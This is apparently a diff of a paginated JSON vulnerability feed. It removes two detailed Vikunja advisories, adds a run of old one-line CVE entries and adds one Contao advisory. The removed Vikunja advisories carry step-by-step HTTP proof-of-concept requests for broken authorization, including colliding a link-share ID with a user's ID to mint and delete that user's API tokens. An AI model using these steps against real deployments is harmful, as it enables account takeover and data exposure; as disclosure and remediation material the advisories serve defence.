@@ -1,21 +1,165 @@
 {
   "version": "1.0",
-  "lastUpdated": "2026-12-10",
+  "lastUpdated": "2026-12-11",
   "source": "CIRCL CVE Search + GitHub Advisory OSV + CISA KEV + NIST NVD",
   "pagination": {
     "page": 71,
     "pageSize": 50,
-    "totalPages": 301,
-    "totalItems": 15043,
+    "totalPages": 302,
+    "totalItems": 15073,
     "hasNextPage": true,
     "hasPrevPage": true
   },
   "cves": [
     {
-      "id": "CVE-2026-68582",
-      "summary": "## Summary\n\nThe task-collection endpoint `GET /api/v1/projects/{project}/views/{view}/tasks` loads the requested project view straight from the URL path without verifying the caller is authorized for it. For a **link-share token**, the task query is correctly pinned to the share's own project, but the *view* is taken from the attacker-controlled path and never re-validated against the share. A holder of a share link to **any** project can therefore point the endpoint at any other tenant's kanban view and receive that view's bucket records — bucket titles plus the full `created_by` user object (username, name, id) — for every view in the instance. The same missing pre-authorization view load also yields a project/view-ID existence oracle (404 vs. non-404) usable by link shares and ordinary authenticated users alike.\n\n## Details\n\nRoot cause is in `TaskCollection.ReadAll` (`pkg/models/task_collection.go`).\n\n1. The view is resolved from the URL params before any permission check:\n\n```go\n// pkg/models/task_collection.go  (ReadAll)\nif tf.ProjectViewID != 0 {\n    view, err = GetProjectViewByIDAndProject(s, tf.ProjectViewID, tf.ProjectID) // (URL params)\n    ...\n}\n```\n\n`GetProjectViewByIDAndProject` (`pkg/models/project_view.go`) filters only on `WHERE id = ? AND project_id = ?` — it performs no authorization. A valid `(project, view)` pair returns the view; an invalid pair returns `ErrProjectViewDoesNotExist` (HTTP 404).\n\n2. For a link-share caller, the code pins the *task* scope to the token's own project but reuses the attacker-supplied `view`:\n\n```go\nshareAuth, is := a.(*LinkSharing)\nif is {\n    project, err := GetProjectSimpleByID(s, shareAuth.ProjectID)   // token's project\n    ...\n    return getTaskOrTasksInBuckets(s, a, []*Project{project}, view, opts, filteringForBucket, tf.forceFlatTasks)\n    // `view` is the foreign, attacker-controlled view — never validated against shareAuth.ProjectID\n}\n```\n\n3. `getTaskOrTasksInBuckets` → `GetTasksInBucketsForView` (`pkg/models/kanban.go`) reads the buckets of that foreign view directly:\n\n```go\nerr = s.Where(\"project_view_id = ?\", view.ID).OrderBy(\"position\").Find(&buckets)\n...\nusers, err := getUsersOrLinkSharesFromIDs(s, userIDs) // resolves each bucket's created_by\n```\n\nEach returned `Bucket` serializes `CreatedBy *user.User` as `json:\"created_by\"` (`pkg/models/kanban.go`), exposing the creating user's username, name, and id.\n\nThe normal (non-share) path is protected because it runs `getRelevantProjectsFromCollection`, which calls `project.CanRead` on the URL project and returns 403 before any bucket data is produced. Only the `LinkSharing` branch skips that gate, which is why the bucket disclosure is link-share-specific. `ReadAllWeb` (`pkg/web/handler/read_all.go`) performs no permission check of its own, so all authorization for this endpoint lives inside `ReadAll`.\n\nScope of the leak (verified against fixtures): the *tasks* returned inside the buckets are still constrained to the share's own project (`getRawTasksForProjects` filters `tasks.project_id IN opts.projectIDs`, derived from the share's project). So victim task **contents do not leak**; what leaks is the foreign view's bucket structure and, critically, the `created_by` user identities of arbitrary buckets instance-wide.\n\nIntroduced in v0.24.0 by the per-view kanban feature (`feat(views)!: return tasks in buckets by view`), which added the `views/{view}/tasks` endpoint and the foreign-view bucket load. The link-share branch predates it, but the two only combine into this bug from v0.24.0 onward.\n\n## Impact\n\nA holder of a link-share token to any single project (link shares are designed to be handed out, often semi-publicly) can:\n\n- **Enumerate all project and view IDs instance-wide.** IDs are sequential auto-increment integers; an invalid `(project, view)` pair returns 404 while a valid one returns 200, giving a reliable existence oracle across all tenants.\n- **Disclose the `created_by` user of any kanban view's buckets** — username, display name, and user id. Because Vikunja auto-creates a default project with a Kanban view for every user, iterating view IDs enumerates usernames and user IDs for essentially every account on the instance.\n- **Disclose bucket titles** of every kanban view in the instance.\n\nThis is a cross-tenant broken-object-level-authorization bypass. It does not disclose victim task contents through this path, but instance-wide username/user-id enumeration plus kanban structure disclosure is a meaningful PII and reconnaissance exposure that defeats the tenant isolation the permission model is meant to enforce. The ID-enumeration oracle additionally works for any ordinary authenticated user (invalid combo → 404 vs. inaccessible combo → 403), because the view is loaded before the `CanRead` check.\n\n## Proof of Concept\n\nPrerequisites: link sharing enabled (default), a share link to any project (call it project A), and any second project B (e.g. another tenant's) with a kanban view V_B.\n\n1. Authenticate the share link to obtain a share JWT:\n   `POST /api/v1/shares/{shareHash}/auth`\n2. Using that token, request a foreign kanban view's tasks:\n   `GET /api/v1/projects/{B}/views/{V_B}/tasks`\n3. The 200 response is a list of `Bucket` objects belonging to view `V_B` — each with `title` and a populated `created_by` (username, name, id) — even though the token has no relationship to project B.\n4. Iterate `{B}`/`{V_B}` over sequential integers: valid pairs return bucket lists (harvest usernames/ids), invalid pairs return 404.\n\nVerified locally against the model fixtures: a `LinkSharing{ProjectID: 1}` (project 1 owned by user 1) calling `TaskCollection{ProjectID: 2, ProjectViewID: 8}.ReadAll` (project 2 owned by user 3) returns project 2's buckets (`\"testbucket4 - other project\"`, `\"testbucket40\"`) with their `created_by` user objects populated, and no error — while a nonexistent view id returns `ErrProjectViewDoesNotExist`.\n\n## Recommended Fix\n\nIn `TaskCollection.ReadAll`, before the view is loaded, pin the requested project to the link share's own project so any foreign view resolves to a 404 instead of leaking:\n\n```go\nif shareAuth, is := a.(*LinkSharing); is {\n    tf.ProjectID = shareAuth.ProjectID\n}\n```\n\nThis is consistent with the existing behavior that already forces the task query to `shareAuth.ProjectID`, and it closes both the bucket disclosure and the share-token half of the enumeration oracle. As defence-in-depth, resolve the view's authorization against the authenticated caller for every auth type (not just link shares), so the endpoint never loads a view the caller cannot read — closing the 404-vs-403 existence oracle for ordinary users as well.",
-      "cvssScore": 9.3,
-      "severity": "Critical",
+      "id": "CVE-1999-0086",
+      "summary": "AIX routed allows remote users to modify sensitive files.",
+      "cvssScore": 5,
+      "severity": "Medium",
+      "published": "1998-01-08",
+      "modified": null,
+      "cwe": null,
+      "references": [
+        "https://exchange.xforce.ibmcloud.com/vulnerabilities/CVE-1999-0086",
+        "https://exchange.xforce.ibmcloud.com/vulnerabilities/CVE-1999-0086"
+      ],
+      "vulnerableProducts": [],
+      "isExploited": false
+    },
+    {
+      "id": "CVE-1999-0271",
+      "summary": "Progressive Networks Real Video server (pnserver) can be crashed remotely.",
+      "cvssScore": 5,
+      "severity": "Medium",
+      "published": "1998-01-15",
+      "modified": null,
+      "cwe": null,
+      "references": [
+        "https://exchange.xforce.ibmcloud.com/vulnerabilities/CVE-1999-0271",
+        "https://exchange.xforce.ibmcloud.com/vulnerabilities/CVE-1999-0271"
+      ],
+      "vulnerableProducts": [],
+      "isExploited": false
+    },
+    {
+      "id": "CVE-1999-0264",
+      "summary": "htmlscript CGI program allows remote read access to files.",
+      "cvssScore": 5,
+      "severity": "Medium",
+      "published": "1998-01-27",
+      "modified": null,
+      "cwe": null,
+      "references": [
+        "https://exchange.xforce.ibmcloud.com/vulnerabilities/CVE-1999-0264",
+        "https://exchange.xforce.ibmcloud.com/vulnerabilities/CVE-1999-0264"
+      ],
+      "vulnerableProducts": [],
+      "isExploited": false
+    },
+    {
+      "id": "CVE-1999-0087",
+      "summary": "Denial of service in AIX telnet can freeze a system and prevent users from accessing the server.",
+      "cvssScore": 5,
+      "severity": "Medium",
+      "published": "1998-02-01",
+      "modified": null,
+      "cwe": null,
+      "references": [
+        "http://www.osvdb.org/7992",
+        "http://www.osvdb.org/7992"
+      ],
+      "vulnerableProducts": [],
+      "isExploited": false
+    },
+    {
+      "id": "CVE-1999-0305",
+      "summary": "The system configuration control (sysctl) facility in BSD based operating systems OpenBSD 2.2 and earlier, and FreeBSD 2.2.5 and earlier, does not properly restrict source routed packets even when the (1) dosourceroute or (2) forwarding variables are set, which allows remote attackers to spoof TCP connections.",
+      "cvssScore": 5,
+      "severity": "Medium",
+      "published": "1998-02-01",
+      "modified": null,
+      "cwe": null,
+      "references": [
+        "http://www.openbsd.org/advisories/sourceroute.txt",
+        "http://www.osvdb.org/11502",
+        "https://exchange.xforce.ibmcloud.com/vulnerabilities/736",
+        "http://www.openbsd.org/advisories/sourceroute.txt",
+        "http://www.osvdb.org/11502"
+      ],
+      "vulnerableProducts": [],
+      "isExploited": false
+    },
+    {
+      "id": "CVE-2003-0403",
+      "summary": "Vignette StoryServer 5 and Vignette V/5 allows remote attackers to read and modify license information, and cause a denial of service (service halt) by directly accessing the /vgn/license template.",
+      "cvssScore": 7.5,
+      "severity": "High",
+      "published": "2003-06-30",
+      "modified": null,
+      "cwe": null,
+      "references": [
+        "http://marc.info/?l=bugtraq&m=105405789924612&w=2",
+        "http://www.iss.net/security_center/static/12072.php",
+        "http://www.s21sec.com/es/avisos/s21sec-021-en.txt",
+        "http://www.securityfocus.com/bid/7694",
+        "http://marc.info/?l=bugtraq&m=105405789924612&w=2"
+      ],
+      "vulnerableProducts": [],
+      "isExploited": false
+    },
+    {
+      "id": "CVE-2001-1073",
+      "summary": "Webridge PX Application Suite allows remote attackers to obtain sensitive information via a malformed request that generates a server error message, which includes full pathname or internal IP address information in the variables (1) APPL_PHYSICAL_PATH, (2) PATH_TRANSLATED, and (3) LOCAL_ADDR.",
+      "cvssScore": 5,
+      "severity": "Medium",
+      "published": "2001-08-31",
+      "modified": null,
+      "cwe": null,
+      "references": [
+        "http://www.securityfocus.com/archive/1/204725",
+        "http://www.securityfocus.com/bid/3182",
+        "https://exchange.xforce.ibmcloud.com/vulnerabilities/6993",
+        "http://www.securityfocus.com/archive/1/204725",
+        "http://www.securityfocus.com/bid/3182"
+      ],
+      "vulnerableProducts": [],
+      "isExploited": false
+    },
+    {
+      "id": "CVE-1999-0960",
+      "summary": "IRIX cdplayer allows local users to create directories in arbitrary locations via a command line option.",
+      "cvssScore": 7.2,
+      "severity": "High",
+      "published": "1998-03-20",
+      "modified": null,
+      "cwe": null,
+      "references": [
+        "ftp://patches.sgi.com/support/free/security/advisories/19980301-01-PX",
+        "ftp://patches.sgi.com/support/free/security/advisories/19980301-01-PX"
+      ],
+      "vulnerableProducts": [],
+      "isExploited": false
+    },
+    {
+      "id": "CVE-1999-0190",
+      "summary": "Solaris rpcbind can be exploited to overwrite arbitrary files and gain root access.",
+      "cvssScore": 7.2,
+      "severity": "High",
+      "published": "1998-04-08",
+      "modified": null,
+      "cwe": null,
+      "references": [
+        "http://sunsolve.sun.com/pub-cgi/retrieve.pl?doctype=coll&doc=secbull/167",
+        "http://sunsolve.sun.com/pub-cgi/retrieve.pl?doctype=coll&doc=secbull/167"
+      ],
+      "vulnerableProducts": [],
+      "isExploited": false
+    },
+    {
+      "id": "CVE-2026-107850",
+      "summary": "`core-bundle/config/services.yaml` registers the preview access voter with the class `Contao\\CoreBundle\\Security\\Voter\\DataContainer\\PreviewAccessVoter`, but the class shipped on disk is named `PreviewVoter`. Symfony resolves the class with `getReflectionClass($class, false)`, gets `null`, silently skips the interface based autoconfiguration that would have tagged it as a voter, and the now untagged private service is removed when the container is compiled. The application boots without a warning, and the ownership rule in `PreviewVoter::hasAccess()` is never executed. `tl_preview_link` has no compensating SQL filter on `createdBy`, so any non administrator back end user whose group holds the `preview_link` module reads every preview link on the installation and lifts the already signed share URLs straight out of the list. Following one grants front end preview of the target page, with `showUnpublished` and with no page permission check, to anyone at all.\n\n### Impact\n\nA non administrator back end user reads every preview link on the installation, including links created by administrators, and lifts the already signed share URLs out of the list. Following one grants front end preview of the target page with `showUnpublished` and with no page permission check at all, so unpublished or embargoed content becomes readable by a user who has no rights on those pages, and by anyone that user forwards the URL to.\n\n**Honesty caveat, stated because it bounds the severity.** `UpdateAction` on a record owned by someone else was denied in our lab by `DcaPermissionVoter`, so we do not claim that a foreign preview link can be edited or deleted.",
+      "cvssScore": 4.3,
+      "severity": "Medium",
       "published": "2026-10-09",
       "modified": "2026-10-09",
       "cwe": {
@@ -23,891 +167,729 @@
         "name": "Authorization Bypass Through User-Controlled Key"
       },
       "references": [
-        "https://github.com/go-vikunja/vikunja/security/advisories/GHSA-rj9j-8772-4h6c",
-        "https://nvd.nist.gov/vuln/detail/CVE-2026-68582",
-        "https://github.com/go-vikunja/vikunja/releases/tag/v2.4.0",
-        "https://www.vulncheck.com/advisories/vikunja-broken-object-level-authorization-via-link-share-token",
-        "https://github.com/advisories/GHSA-rj9j-8772-4h6c"
+        "https://github.com/contao/contao/security/advisories/GHSA-q6wp-fr43-gm9v",
+        "https://github.com/contao/contao/commit/6b483d380a4b2dc61432c4c697e411508f93bf91",
+        "https://github.com/contao/contao/releases/tag/5.7.12",
+        "https://github.com/advisories/GHSA-q6wp-fr43-gm9v"
       ],
       "vulnerableProducts": [
-        "code.vikunja.io/api go"
+        "contao/core-bundle composer"
       ],
       "isExploited": false
     },
     {
-      "id": "CVE-2026-68581",
-      "summary": "Executive Summary\n\nVikunja accepts both regular-user JSON Web Tokens (JWTs) and link-share JWTs through its generic authenticated API route group. A link-share JWT resolves to a `models.LinkSharing` principal whose `GetID()` method returns the numeric `link_shares.id`. The API-token management model then treats that generic numeric value as a `users.id` when it creates, lists, and deletes API tokens.\n\nBecause `users.id` and `link_shares.id` are independent positive sequences, a link share whose ID equals another user's ID is treated as that user by `/api/v1/tokens`. An ordinary authenticated attacker can obtain a target's numeric user ID through authenticated user search and create link shares on an attacker-writable project until the link-share sequence reaches that value. The colliding link-share principal can then list the target's API-token metadata, issue a new API token owned by the target, and delete target-owned API tokens. The newly issued token operates with attacker-selected valid API scopes under the target user's existing permissions.\n\nI reviewed the vulnerable `v2.3.0` source, the introducing commit, the stable tag history, and the inspected main revision directly. I also reviewed the recorded local HTTP and native-router validation results. Dynamic testing used only a local `v2.3.0` Docker deployment with PostgreSQL and synthetic data; I did not test any public, hosted, or otherwise external instance. Historical tags were checked from source rather than exercised dynamically.\n\n| Field | Value |\n| --- | --- |\n| Product | Vikunja API |\n| Status | Validated; disclosure-ready |\n| Confirmed affected stable versions | `v0.22.0` through `v2.3.0`, inclusive |\n| Nearest confirmed unaffected stable version | `v0.21.0` |\n| Introducing commit | `e6b25bd57b537ef9a72b5acdadf446ca5ef77bfa` |\n| Latest inspected affected main revision | `95b7e673fb5ee407498fa4b13e8b4c57847a4a0b` |\n| Fixed version | Unknown; no verified fix commit or release was identified |\n| Severity | High, CVSS v3.1 score 8.1 |\n| Vector | `CVSS:3.1/AV:N/AC:L/PR:L/UI:N/S:U/C:H/I:H/A:N` |\n| Weakness | Primary: CWE-863 (Incorrect Authorization); secondary: CWE-639 |\n\nThe stable range is source-based. The issue first became reachable when commit `e6b25bd57b...` added the authenticated API-token CRUD routes while retaining the generic `web.Auth.GetID()` ownership model. `v0.21.0` does not contain the API-token model or these routes. All containing stable tags from `v0.22.0` through `v2.3.0` retain the vulnerable source-to-sink tuple. Downstream forks and vendor-specific builds were not assessed.\n\n## Background\n\n### Two authenticated principal types share one numeric interface\n\nVikunja's authenticated route group is protected by a common token middleware. That middleware can establish a regular user, an API-token owner, or a link share as the request's `web.Auth` principal. The `/api/v1/tokens` handlers are registered on this generic group in `pkg/routes/routes.go`:\n\n```go\na.Use(SetupTokenMiddleware())\n\n// API Tokens\napiTokenProvider := &handler.WebHandler{\n\tEmptyStruct: func() handler.CObject {\n\t\treturn &models.APIToken{}\n\t},\n}\na.GET(\"/tokens\", apiTokenProvider.ReadAllWeb)\na.PUT(\"/tokens\", apiTokenProvider.CreateWeb)\na.DELETE(\"/tokens/:token\", apiTokenProvider.DeleteWeb)\n```\n\nThe security-sensitive detail is that authentication answers *which object is the principal*, while `web.Auth.GetID()` exposes only an untyped integer. A regular user's ID belongs to the `users` namespace. A link-share ID belongs to the separately allocated `link_shares` namespace. Equality between those integers does not imply that the principals represent the same actor.\n\n### Link-share authentication preserves the share-row ID\n\n`pkg/modules/auth/auth.go` creates a link-share JWT with the share's numeric ID and later resolves that token to a `models.LinkSharing` object:\n\n```go\nclaims[\"type\"] = AuthTypeLinkShare\nclaims[\"id\"] = share.ID\nclaims[\"hash\"] = share.Hash\nclaims[\"project_id\"] = share.ProjectID\n\n// ...\n\nif typ == AuthTypeLinkShare && config.ServiceEnableLinkSharing.GetBool() {\n\ts := db.NewSession()\n\tdefer s.Close()\n\treturn models.GetLinkShareFromClaims(s, claims)\n}\n```\n\nThe `LinkSharing` model declares its own positive auto-incrementing key and returns it unchanged through the generic interface in `pkg/models/link_sharing.go`:\n\n```go\ntype LinkSharing struct {\n\tID int64 `xorm:\"bigint autoincr not null unique pk\" json:\"id\" param:\"share\"`\n\t// ...\n}\n\nfunc (share *LinkSharing) GetID() int64 {\n\treturn share.ID\n}\n```\n\nLink shares are expected to act within the shared project's permission boundary. API-token management is instead a user-account credential boundary: tokens are owned by users and can authorize future requests as those users. The normal invariant should therefore be that only a positively identified regular-user principal may enter API-token management, and its user ID must be used as the owner key.\n\n### Attacker capabilities\n\nThe validated attacker is an ordinary authenticated user, not an administrator. The attacker needs a project they own or can write to so that they can create ordinary link shares. Authenticated user search exposes the matching user's numeric `id` while blanking email addresses in `pkg/routes/api/v1/user_list.go`:\n\n```go\nusers, err := user.ListUsers(s, search, currentUser, nil)\n// ...\nfor in := range users {\n\tusers[in].Email = \"\"\n}\nreturn c.JSON(http.StatusOK, users)\n```\n\nThat response makes the collision target directly discoverable in the tested default flow. An operator's registration policy or user-search restrictions may alter practical target selection, but they do not restore the missing principal-type check at the API-token boundary.\n\n## Vulnerability Details\n\n### Source-to-sink walkthrough\n\nWe first authenticate an ordinary attacker account and learn a candidate `<TARGET_USER_ID>` through `GET /api/v1/users`. We then create link shares on an attacker-writable project. `LinkSharing.Create` resets the caller-supplied ID and lets the database allocate the next value:\n\n```go\nfunc (share *LinkSharing) Create(s *xorm.Session, a web.Auth) (err error) {\n\t// permission and hash generation omitted\n\tshare.SharedByID = a.GetID()\n\t// ...\n\tshare.ID = 0\n\t_, err = s.Insert(share)\n\treturn\n}\n```\n\nThe two database sequences advance independently. When a newly created share has `share.ID == <TARGET_USER_ID>`, authenticating that share gives us a valid, server-issued link-share JWT. `GetAuthFromClaims` resolves it back to the `LinkSharing` row, so the principal passed to generic handlers now returns `<TARGET_USER_ID>` from `GetID()` even though it is not a user.\n\nFrom here, the API-token model crosses the namespace boundary without checking the principal type. Token creation in `pkg/models/api_tokens.go` assigns the generic ID directly to the user-owned `owner_id` column:\n\n```go\nfunc (t *APIToken) Create(s *xorm.Session, a web.Auth) (err error) {\n\t// token generation omitted\n\tt.OwnerID = a.GetID()\n\n\tif err := PermissionsAreValid(t.APIPermissions); err != nil {\n\t\treturn err\n\t}\n\t_, err = s.Insert(t)\n\treturn err\n}\n```\n\nThere is no compensating permission check: `CanCreate` accepts every `web.Auth` implementation.\n\n```go\nfunc (t *APIToken) CanCreate(_ *xorm.Session, _ web.Auth) (bool, error) {\n\treturn true, nil\n}\n```\n\nIf we carry the colliding value into listing, `ReadAll` uses the same generic integer as an owner filter:\n\n```go\nvar where builder.Cond = builder.Eq{\"owner_id\": a.GetID()}\n```\n\nThe list response reveals target-owned token IDs, titles, permission sets, expiry, and creation metadata. It does **not** disclose the raw values of existing target tokens. The more consequential confidentiality path is the new credential returned once at creation: because its stored owner is the target, subsequent API-token authentication resolves the target user and enforces the scopes selected in the create request.\n\nDeletion is the third manifestation of the same missed invariant. Both the permission decision and mutation compare only numeric ownership:\n\n```go\nfunc (t *APIToken) CanDelete(s *xorm.Session, a web.Auth) (bool, error) {\n\ttoken, err := GetAPITokenByID(s, t.ID)\n\tif err != nil {\n\t\treturn false, err\n\t}\n\tif token.OwnerID != a.GetID() {\n\t\treturn false, nil\n\t}\n\t*t = *token\n\treturn true, nil\n}\n\nfunc (t *APIToken) Delete(s *xorm.Session, a web.Auth) (err error) {\n\t_, err = s.Where(\"id = ? AND owner_id = ?\", t.ID, a.GetID()).\n\t\tDelete(&APIToken{})\n\treturn err\n}\n```\n\nCreate, list, and delete are therefore one vulnerability family. They share the same entry point, principal-namespace collision, owner interpretation, and required remediation. Treating the list or delete behavior as separate reports would duplicate the root cause rather than describe independent bugs.\n\n### Expected and actual authorization behavior\n\n| Request with a link-share JWT | Expected | Actual on `v2.3.0` |\n| --- | --- | --- |\n| `GET /api/v1/tokens` | `401` or `403` | `200`; colliding user's token metadata returned |\n| `PUT /api/v1/tokens` | `401` or `403`; no row created | `201`; token row created with the colliding user as owner |\n| `DELETE /api/v1/tokens/<TOKEN_ID>` | `401` or `403`; row retained | `200`; colliding user's token row deleted |\n\nA positive control using a regular-user JWT returned `200`, `201`, and `200` for the same GET, PUT, and DELETE sequence. A fix can therefore reject the link-share principal without changing the intended user-facing API contract.\n\n## Exploitability Analysis\n\n### Strongest validated route: issue a target-owned scoped token\n\nThe strongest route is credential issuance rather than metadata listing. We choose a valid API permission set supported by the target version, submit it through the colliding link-share principal, and receive a one-time API token. The database owner field points to `<TARGET_USER_ID>`. When that token is later presented to an allowed route, normal API-token authentication loads the target user from that owner ID. In the local validation, this path read a private project belonging to the synthetic target.\n\nThe token can also be created with valid write-capable scopes from Vikunja's registered permission catalogue. The impact is bounded by both the selected token scopes and the target user's current permissions; this report does not claim access to every endpoint, administrator privileges, instance-wide compromise, or execution outside the application.\n\n### Reliability and reachability constraints\n\nThe selected target user ID must be greater than or equal to the next link-share sequence value. If the sequence has already passed a target's ID, creating or deleting additional shares cannot move it backward. The validated database behavior was monotonic: deletion did not reuse an ID, and the next share received the next higher value.\n\nWork scales linearly with the gap between the next share ID and `<TARGET_USER_ID>`: one ordinary share creation is needed per sequence step. The local normal-API validation reached its chosen collision after four bounded share creations. No create-specific per-project share quota was found in the inspected path.\n\nRate limiting is disabled by default. When enabled with the source defaults, the limit is 100 requests per 60 seconds. That control can slow a large sequence walk, especially when combined with reverse-proxy limits, but it does not remove the authorization flaw; requests can be paced. Very large ID gaps, custom quotas, user-search restrictions, disabled link sharing, or deployment- specific controls can reduce practicality.\n\n### Additional manifestations and boundaries\n\nListing target-token metadata is useful for selecting a token ID for deletion and reveals credential-management state, but not existing raw token values. Deletion can revoke a target's integrations or alter their credential state. Both are integrity-relevant manifestations of the same collision used for issuance.\n\nNo service-level availability impact was established; token deletion is scored as integrity impact, so the vector uses `A:N`. The validated primitive does not establish browser-session takeover, password change, TOTP bypass, remote code execution, or an administrator boundary bypass. Adjacent user-account routes reviewed during validation either rejected link shares explicitly or depended on claims absent from issuer-generated link-share JWTs.\n\n### Severity and weakness mapping\n\n`CVSS:3.1/AV:N/AC:L/PR:L/UI:N/S:U/C:H/I:H/A:N` scores **8.1 High**.\n\n- `AV:N`: the vulnerable HTTP API is remotely reachable when the deployment exposes Vikunja normally.\n- `AC:L`: no race, secret target identifier, or non-default setting is needed in the validated default flow. The monotonic reachability condition and request count affect target selection and effort, but not an outcome beyond the attacker's control once a reachable target is chosen.\n- `PR:L`: an ordinary authenticated account with a writable project is enough.\n- `UI:N`: no target-user action is required.\n- `S:U`: the confused authorization remains within Vikunja's security authority.\n- `C:H/I:H`: a target-owned token can expose private target data and exercise selected valid write scopes under the target's permissions; the attacker can also create and delete target-owned credentials.\n- `A:N`: no service-level availability impact was validated.\n\nThe primary weakness is CWE-863 because a principal type is not authorized before a user-owned credential operation. CWE-639 is a useful secondary label for the numeric owner-key collision, but it describes the same failure rather than a second vulnerability.\n\n## Proof of Concept\n\n### Safety and prerequisites\n\nUse a disposable local deployment with synthetic accounts and data. Do not run this sequence against a public or third-party instance. The requests below are deliberately discrete and redacted; no automation or runnable exploit is included.\n\nPrerequisites:\n\n1. Link sharing is enabled.\n2. A synthetic ordinary attacker account can search users.\n3. The attacker owns or can write to `<ATTACKER_PROJECT_ID>`.\n4. `<TARGET_USER_ID>` is at or above the next link-share ID.\n5. The target owns `<TARGET_PRIVATE_PROJECT_ID>` and the attacker account cannot read it before the test.\n\n### Minimal redacted request sequence\n\nFirst, we discover the synthetic target's numeric ID using the ordinary attacker session:\n\n```http\nGET /api/v1/users?s=<REDACTED_TARGET_USERNAME> HTTP/1.1\nHost: <LOCAL_VIKUNJA_HOST>\nAuthorization: Bearer <REDACTED_ATTACKER_JWT>\n```\n\nThe relevant redacted response field is:\n\n```text\nid=<TARGET_USER_ID>\n```\n\nNext, we create an ordinary link share on an attacker-writable project. Repeat this request as individual lab actions only while the returned ID is lower than `<TARGET_USER_ID>`; stop immediately if it is higher.\n\n```http\nPUT /api/v1/projects/<ATTACKER_PROJECT_ID>/shares HTTP/1.1\nHost: <LOCAL_VIKUNJA_HOST>\nAuthorization: Bearer <REDACTED_ATTACKER_JWT>\nContent-Type: application/json\n\n{\"name\":\"collision-validation\",\"permission\":0}\n```\n\nAt the vulnerable state, the server returns a share whose redacted values satisfy:\n\n```text\n<CREATED_SHARE_ID> == <TARGET_USER_ID>\n<REDACTED_SHARE_HASH> identifies that share\n```\n\nWe authenticate the colliding share through the normal link-share endpoint:\n\n```http\nPOST /api/v1/shares/<REDACTED_SHARE_HASH>/auth HTTP/1.1\nHost: <LOCAL_VIKUNJA_HOST>\nContent-Type: application/json\n\n{}\n```\n\nStore the returned credential only as `<REDACTED_LINK_SHARE_JWT>`. With that server-issued link-share JWT, the following request should be rejected but is accepted on `v2.3.0`:\n\n```http\nGET /api/v1/tokens HTTP/1.1\nHost: <LOCAL_VIKUNJA_HOST>\nAuthorization: Bearer <REDACTED_LINK_SHARE_JWT>\n```\n\nThe response returns metadata for tokens owned by `<TARGET_USER_ID>`. It does not return their raw credential values.\n\nWe then request a new token with a narrow read scope sufficient for the private project check:\n\n```http\nPUT /api/v1/tokens HTTP/1.1\nHost: <LOCAL_VIKUNJA_HOST>\nAuthorization: Bearer <REDACTED_LINK_SHARE_JWT>\nContent-Type: application/json\n\n{\n  \"title\": \"collision-validation\",\n  \"permissions\": {\"projects\": [\"read_one\"]},\n  \"expires_at\": \"<FUTURE_TIMESTAMP>\"\n}\n```\n\nRecord the one-time returned value only as `<REDACTED_CREATED_API_TOKEN>` and the returned row ID only as `<CREATED_TOKEN_ID>`. Presenting the new token to the target's private project endpoint demonstrates the cross-account result:\n\n```http\nGET /api/v1/projects/<TARGET_PRIVATE_PROJECT_ID> HTTP/1.1\nHost: <LOCAL_VIKUNJA_HOST>\nAuthorization: Bearer <REDACTED_CREATED_API_TOKEN>\n```\n\nExpected secure behavior is rejection because the attacker account has no access to that project and a link share should never mint a user-owned API token. Actual vulnerable behavior is a successful response under the target user's project permissions.\n\nFinally, the same colliding link-share JWT can delete a target-owned token:\n\n```http\nDELETE /api/v1/tokens/<TARGET_TOKEN_ID> HTTP/1.1\nHost: <LOCAL_VIKUNJA_HOST>\nAuthorization: Bearer <REDACTED_LINK_SHARE_JWT>\n```\n\nOn a vulnerable target, this returns success and removes the matching target-owned row. A secure implementation should return `401` or `403` and retain the row.\n\n### Representative validated result\n\n```text\nuser_search_exposed_target_id=true\ncollision_is_exact=true\nbounded_share_creations=4\ncreated_token_owner_is_target=true\ncreated_token_read_target_private_project=true\nlink_share_get_tokens_status=200\nlink_share_put_tokens_status=201\nlink_share_delete_token_status=200\nregular_user_positive_control=passed\n```\n\nAll values in this report are symbolic or redacted. The local validation removed the created API-token rows, link-share rows, and explicit test projects; cleanup counts were zero. Raw JWTs, API tokens, existing target-token values, passwords, cookies, and authorization values were not retained in the report.\n\n## Remediation\n\n### Restore a typed principal invariant\n\nEvery API-token management operation should positively require a regular-user principal before any numeric ID reaches an owner comparison, query, insertion, or deletion. A denylist that rejects only `LinkSharing` would be weaker because future `web.Auth` implementations could recreate the same namespace confusion. The safer invariant is: *API-token ownership is derived only from a verified user principal and never from a generic `GetID()` value*.\n\nOne possible shape is a shared resolver used by create, list, delete, and their permission methods. The following is illustrative rather than an applied patch; the concrete error should follow Vikunja's existing permission-error conventions:\n\n```go\nfunc apiTokenUserID(a web.Auth) (int64, bool) {\n\tu, ok := a.(*user.User)\n\tif !ok || u.ID <= 0 {\n\t\treturn 0, false\n\t}\n\treturn u.ID, true\n}\n```\n\nEach API-token method should fail closed when the boolean is false, then use the returned `userID` for every `owner_id` operation. Applying the check only to creation would leave metadata disclosure and deletion exposed; applying it only in route registration would leave model-level callers dependent on a fragile external invariant. Defense in depth at both the route/service boundary and the user-owned model boundary is preferable.\n\nLonger term, principal identity should include its namespace or type rather than relying on interchangeable integers. A typed principal discriminator, separate interfaces for user-owned operations, or a structured identity such as `(principal_type, principal_id)` would make this class of collision harder to introduce elsewhere.\n\n### Regression coverage\n\nAdd full-router tests using a real issuer-generated link-share JWT whose share ID equals a fixture user's ID. The secure assertions should be:\n\n- link-share `GET /api/v1/tokens` returns `401` or `403` and exposes no target token metadata;\n- link-share `PUT /api/v1/tokens` returns `401` or `403` and creates no row;\n- link-share `DELETE /api/v1/tokens/<TOKEN_ID>` returns `401` or `403` and retains the target row;\n- regular-user JWT GET, PUT, and DELETE retain their existing successful behavior;\n- a non-user `web.Auth` test double with a colliding positive ID is rejected, preventing the fix from depending on one concrete link-share type.\n\nThe current vulnerable `v2.3.0` router produced `200`, `201`, and `200` for the three negative cases, including the expected create/delete database side effects. Those tests should pass only after the typed-principal invariant is implemented. Any fix should also be verified against the inspected main revision, whose API-token model has evolved but still lacks a positive regular-user gate.\n\n### Disclosure and redaction notes\n\nThis report is prepared for private coordinated disclosure and has not been submitted or published. A review of the public official advisory index did not identify the same API-token principal-ID collision root cause, but that screen cannot rule out private, pending, or future duplicates. No fixed version is claimed.\n\nThe reproduction uses only symbolic placeholders and synthetic observations. No raw credential, real account identifier, internal host detail, or external target result is included. No product patch, automated exploit, public issue, or pull request accompanies this report.\n\n## Summary\n\nVikunja routes API-token management through a generic authenticated principal and derives user-owned token authorization from `web.Auth.GetID()`. A link-share principal returns its independent share-row ID through that same interface. When the numeric values collide, the application mistakes a link share for an unrelated user at the API-token owner 